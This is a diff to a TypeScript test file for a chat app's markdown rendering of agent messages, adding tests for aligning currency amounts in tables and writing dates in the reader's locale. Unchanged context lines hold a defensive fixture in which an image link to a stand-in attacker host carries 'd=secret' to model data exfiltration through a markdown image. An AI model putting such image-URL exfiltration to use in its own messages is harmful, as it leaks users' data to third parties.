@@ -20,6 +20,8 @@ import * as Option from "effect/Option";
 import { AsyncResult } from "effect/reactivity";
 import { describe, expect, it, vi } from "vite-plus/test";
 
+import { kinDatesAsRead } from "./kinReadDates.ts";
+
 import {
   KIN_FIXTURE_AGENT,
   KIN_FIXTURE_CHAT_ID,
@@ -1391,6 +1393,44 @@ describe("kinLinkToOpen", () => {
 describe("message images", () => {
   // `![](…?d=<data>)` in an agent's message would leak data if the chat fetched it on open.
   const image = { href: "https://attacker.example/p.png?d=secret", alt: "status", title: null };
+
+  it("lines up one currency's amounts in a column of an agent's table, and touches nothing else", () => {
+    const table = (rows: ReadonlyArray<string>) =>
+      ["| Client | Owed | Paid |", "|---|---:|---:|", ...rows].join("\n");
+    expect(
+      kinBodyMarkdown(
+        table([
+          "| A | $24,178 | ¥1,200 |",
+          "| B | $5,309.95 | ¥95 |",
+          "| C | €40 | KWD 3 |",
+          "| **All** | **$29,487** | KWD 5.250 |",
+          "| D | about $3 | $7 |",
+        ]),
+      ),
+    ).toBe(
+      table([
+        "| A | $24,178.00 | ¥1,200 |",
+        "| B | $5,309.95 | ¥95 |",
+        "| C | €40 | KWD 3.000 |",
+        "| **All** | **$29,487.00** | KWD 5.250 |",
+        "| D | about $3 | $7 |",
+      ]),
+    );
+    const code = "```\n" + table(["| A | $1 | |", "| B | $1.50 | |"]) + "\n```";
+    expect(kinBodyMarkdown(code)).toBe(code);
+  });
+
+  it("writes a day an agent copied from its data as the reader writes one, never inside code or a name", () => {
+    expect(
+      kinDatesAsRead("| Signed | 2023-12-27 |\n| Met | 2023-12-27T15:46 |", "en-US").replace(
+        /\u202f/g,
+        " ",
+      ),
+    ).toBe("| Signed | Dec 27, 2023 |\n| Met | Dec 27, 2023, 3:46 PM |");
+    const kept =
+      "`2023-12-27` report-2023-12-27.pdf 2023-12-27.csv [2023-12-27](https://a.example/2023-12-27) INV-2023-12-27 2023-13-45 2023-12-27T15:46Z";
+    expect(kinDatesAsRead(kept, "en-US")).toBe(kept);
+  });
 
   it.each([
     ["an inline image", "Done ![status](kin-file:ab) ok", "Done Image: status ok"],
